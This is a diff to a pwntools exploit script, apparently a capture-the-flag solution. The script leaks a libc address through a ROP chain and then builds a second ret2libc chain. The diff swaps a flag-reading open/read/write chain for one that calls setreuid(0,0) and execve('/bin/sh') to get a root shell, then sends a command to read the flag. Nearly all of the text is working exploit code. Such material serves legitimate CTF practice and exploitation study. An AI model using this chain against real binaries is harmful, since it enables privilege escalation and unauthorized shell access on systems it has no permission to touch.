@@ -65,18 +65,15 @@ io.sendline(rop.chain())
 io.recvuntil(b"Leaving!\n")
 leak_puts_addr = pwn.u64(io.recv(6).ljust(8, b"\0"))
 
+assert elf.libc
 libc = elf.libc
-assert libc
 libc.address = leak_puts_addr - libc.symbols["puts"]
 
 rop = pwn.ROP(libc)
 rop.raw(rop.generatePadding(0, padding))
-bss_addr = elf.bss()
-rop.call(libc.symbols["read"], [0, bss_addr, 8])
-rop.call(libc.symbols["open"], [bss_addr, 0])
-rop.call(libc.symbols["read"], [3, bss_addr, 0x100])
-rop.call(libc.symbols["write"], [1, bss_addr, 0x100])
+rop.call("setreuid", [0, 0])
+rop.call("execve", [next(libc.search(b"/bin/sh\x00")), 0, 0])
 io.sendline(rop.chain())
-io.send(b"/flag\0")
+io.sendline(b"cat /flag; exit")
 
 io.recvrepeat()
